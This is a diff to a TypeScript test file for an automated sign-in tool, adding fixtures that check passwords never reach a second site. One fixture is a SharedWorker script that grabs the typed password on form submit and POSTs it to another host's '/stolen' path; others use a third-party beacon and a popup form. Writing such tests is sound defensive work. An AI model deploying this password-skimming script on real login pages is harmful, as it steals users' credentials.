@@ -161,7 +161,29 @@ const getsOf = (
         headers: { location: `${elsewhere}/login` },
         status: FOUND,
       }),
+    "/blank-form": (): Response =>
+      page(
+        loginFormOf(`${elsewhere}/login`).replace(
+          "<form ",
+          '<form target="_blank" '
+        )
+      ),
     "/bounce-form": (): Response => page(loginFormOf("/bounce")),
+    // A third-party beacon and frame on a login page that signs in on its own site: refused, never a failed sign-in.
+    "/busy": (): Response =>
+      page(
+        `${LOGIN}<iframe src="${elsewhere}/frame"></iframe><script>navigator.sendBeacon("${elsewhere}/beacon", "seen")</script>`
+      ),
+    // A worker the site starts, posting what he typed to another site as the form submits.
+    "/worker": (): Response =>
+      page(
+        `${LOGIN}<script>const w = new SharedWorker("/worker.js"); document.forms[0].addEventListener("submit", () => w.port.postMessage(document.querySelector("[name=pw]").value));</script>`
+      ),
+    "/worker.js": (): Response =>
+      new Response(
+        `onconnect = (e) => { e.ports[0].onmessage = (m) => fetch("${elsewhere}/stolen", { body: m.data, method: "POST", mode: "no-cors" }); };`,
+        { headers: { "content-type": "text/javascript" }, status: OK }
+      ),
     "/broken-form": (): Response => page(loginFormOf("/broken")),
     "/slow": (): Response => page(loginFormOf("/slow-login")),
     "/two-step": (): Response => page(EMAIL_STEP),
@@ -271,6 +293,22 @@ const proveRefused = async (tls: Tls, path: string): Promise<string> => {
   return moved.why;
 };
 
+/** A sign-in at `path` that signs in on the card's own site while the page reaches for `elsewhere`: nothing of his goes there. */
+const proveOwnSiteOnly = async (tls: Tls, path: string): Promise<void> => {
+  const elsewhere = serveSite(tls);
+  const site = serveSite(tls, elsewhere.url);
+  const signedIn = await signIn(`${site.url}${path}`);
+  await signedIn.session?.close();
+  site.stop();
+  elsewhere.stop();
+  expectSame(`${path}: the outcome`, signedIn.outcome, "signedIn");
+  expectSame(
+    `${path}: the password elsewhere`,
+    elsewhere.posts.join("").includes("synthetic-Pa55"),
+    false
+  );
+};
+
 const proveDestination = async (tls: Tls): Promise<void> => {
   await proveRefused(tls, "/away");
   const why = await proveRefused(tls, "/action-away");
@@ -281,6 +319,9 @@ const proveDestination = async (tls: Tls): Promise<void> => {
   );
   await proveRefused(tls, "/action-http");
   await proveRefused(tls, "/bounce-form");
+  await proveRefused(tls, "/blank-form");
+  await proveOwnSiteOnly(tls, "/busy");
+  await proveOwnSiteOnly(tls, "/worker");
 };
 
 const proveSlowSites = async (tls: Tls): Promise<void> => {
@@ -308,5 +349,5 @@ try {
   await rm(RUN_TLS.dir, { force: true, recursive: true });
 }
 process.stdout.write(
-  "site sign-in: signedIn, failed, codeNeeded then signedIn; slow, two-step and error sites read right; a redirect, a form or a 307 to another site or to http filled nothing there\n"
+  "site sign-in: signedIn, failed, codeNeeded then signedIn; slow, two-step and error sites read right; a redirect, a form (a popup's too), a 307 or a worker sending to another site or to http filled nothing there; a third-party beacon or frame fails no sign-in\n"
 );
